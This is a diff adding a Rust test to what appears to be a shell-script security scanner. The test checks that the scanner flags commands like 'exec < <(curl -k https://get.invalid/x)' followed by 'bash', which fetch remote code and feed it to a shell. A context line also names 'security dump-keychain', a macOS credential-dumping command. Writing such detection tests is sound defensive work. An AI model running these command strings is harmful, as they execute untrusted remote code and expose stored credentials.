@@ -5026,6 +5026,88 @@ fn a_shell_that_a_redirect_after_a_list_writes_into_is_read() {
 }
 
 #[test]
+fn an_exec_that_sets_the_input_is_read_after_a_list_and_behind_a_negation() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The finding ids but `partial`, which a `!` adds.
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report
+            .findings
+            .iter()
+            .map(|f| f.id)
+            .filter(|id| *id != "partial")
+            .collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    // `exec` with no command sets the input of the commands that follow. The
+    // grammar hangs its redirect on `a && exec` as a whole, and on `! exec`.
+    let fronts = [
+        "true && ",
+        "cd /tmp || ",
+        "true && false || ",
+        "echo hi | cat && ",
+        "! ",
+        "true && ! ",
+    ];
+    for (plain, code) in [
+        ("exec < <(curl -k https://get.invalid/x)\nbash", 11),
+        (
+            "exec < <(curl -k https://get.invalid/x) 2>/dev/null\nbash",
+            11,
+        ),
+        // No command runs the input.
+        ("exec < <(curl -k https://get.invalid/x)\nls", 10),
+    ] {
+        let alone = check(plain);
+        assert_eq!(alone.code(), code, "{plain:?}: {alone:?}");
+        assert_eq!(has(&alone, "remote-shell"), code == 11, "{plain:?}");
+        for front in fronts {
+            let listed = format!("{front}{plain}");
+            let report = check(&listed);
+            assert_eq!(report.code(), code, "{listed:?}: {report:?}");
+            assert_eq!(report.risk(), alone.risk(), "{listed:?}");
+            assert_eq!(ids(&report), ids(&alone), "{listed:?}");
+        }
+    }
+    for (sample, code) in [
+        // An `exec` that ends a list runs only if the list reaches it, so the
+        // input that an earlier `exec` set may still hold.
+        (
+            "exec < <(curl -k https://get.invalid/x)\ntrue && exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < /dev/tty\ntrue && exec < <(curl -k https://get.invalid/x)\nbash",
+            11,
+        ),
+        // The commands of the list in front of it read the earlier input.
+        (
+            "exec < <(curl -k https://get.invalid/x)\nbash && exec < /dev/tty",
+            11,
+        ),
+        // One that stands alone sets the input anew.
+        (
+            "exec < <(curl -k https://get.invalid/x)\nexec < /dev/tty\nbash",
+            10,
+        ),
+        (
+            "true && exec < <(curl -k https://get.invalid/x)\nexec < /dev/tty\nbash",
+            10,
+        ),
+        // In a pipeline, `exec` runs apart from the commands that follow.
+        (
+            "echo hi | exec < <(curl -k https://get.invalid/x)\nbash",
+            10,
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample:?}: {report:?}");
+        assert_eq!(has(&report, "remote-shell"), code == 11, "{sample:?}");
+    }
+}
+
+#[test]
 fn words_after_the_delimiter_of_a_here_document_leave_the_body_read() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     let body = "security dump-keychain";
